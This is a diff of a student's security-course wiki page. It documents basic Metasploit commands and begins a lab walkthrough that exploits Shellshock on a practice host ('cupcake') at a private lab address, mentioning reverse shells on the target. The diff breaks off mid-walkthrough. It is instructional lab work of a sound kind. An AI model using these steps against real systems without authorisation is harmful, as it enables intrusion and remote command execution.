@@ -1,13 +1,11 @@
 ## Introduction
 
-For this week the Metasploit framework was used for exploiting cupcake and nancurinir again.
+For this week the Metasploit framework was used for exploiting cupcake and nancurinir again. 
 
 - [General Metasploit commands](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-week-11/#general-metasploit-commands)
-- [Cupcake Walkthrough](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-week-11/#cupcake-walkthrough)
-- [Nancurinir Walkthrough](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-week-11/#nancurinir-walkthrough)
+- [Cupcake Exploitation Walkthrough](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-week-11/#cupcake-walkthrough)
+- [Nancurinir Exploitation Walkthrough](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-week-11/#nancurinir-walkthrough)
 - [Reflection](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-week-11/#reflection)
-
-
 
 ## General Metasploit commands
 To start Metasploit use the following command 
@@ -17,33 +15,61 @@ sudo msfconsole
 
 After to search through Metasploit use the search command. This can be used to find related exploit for something such as phpmyadmin 
 ```
-search
+search [enter phrase here]
+```
+
+Once a module to use has been decided select the module
+```
+select [module name]
+```
+Then its best to list out the options for said module as each one is unique and can do many different things
+```
+options
+```
+For most modules these options will need to be changed in some capacity depending on what the pentester wants. To change an option use `set` command
+```
+set [option name] [new value] 
+```
+
+After the options for the modele are set. if an exploit module was used, then a payload will be used. After selecting the payload use the `show payloads` command to see other payloads compatible with the exploit.
+```
+show payloads
+```
+Now that the options and payloads were set its ready to try run the exploit. Although a neat feature for some modules is they can check to see if a host is even vulnerable to a particular exploit using the following command
+```
+check
+```
+
+If the result says the host appears vulnerable, or for any modules which don't support checking the next phase is to run the metasploit module against the target
+```
+exploit
+```
+If everything went correctly then the module will work. For exploit modules it may drop the payload on the target which could've been a reverse shell. This will allow the pentester to execute commands on the target system. With metasploit there can be several sessions to push a current session into the background use the following command 
+```
+background
+```
+To view all the current sessions active use the following command 
+```
+sessions -i
+```
+Then to select a particular session use the following command 
+```
+sessions -i [id number]
 ```
 
 ## Cupcake Walkthrough
 
-First Metasploit was started with 
+For this first demonstration metasploit was used to leverage the shell-shock vulnerability on cupcake. First Metasploit was started as sudo.
 
 ![start metasploit](https://user-images.githubusercontent.com/61421800/142649019-63152baf-f909-4a27-be15-ab3aaf52b96f.PNG)
 
-To use a particular exploit use the following command 
-```
-use [enter name of exploit here]
-```
-Then its best to check the options of the particular exploit as they will likely need to be changed. Use the following command to see all the options
-```
-options
-```
-To change the settings use `set`. To change the RHOST and TARGETUI the following commands were used 
+After the module exploit/multi/http/apache_mod_cgi_bash_env_exec was used. 
 
+![use-exploit](https://user-images.githubusercontent.com/61421800/142650321-f7909366-f91f-4cab-aa0c-6a59699d8fcb.PNG)
 ```
 set RHOSTS 10.0.5.23
 set TARGETURI /cgi-bin/status
 ```
-
-![use-exploit](https://user-images.githubusercontent.com/61421800/142650321-f7909366-f91f-4cab-aa0c-6a59699d8fcb.PNG)
-
-
 
 After the exploit has been configured to run it use the following command 
 ```
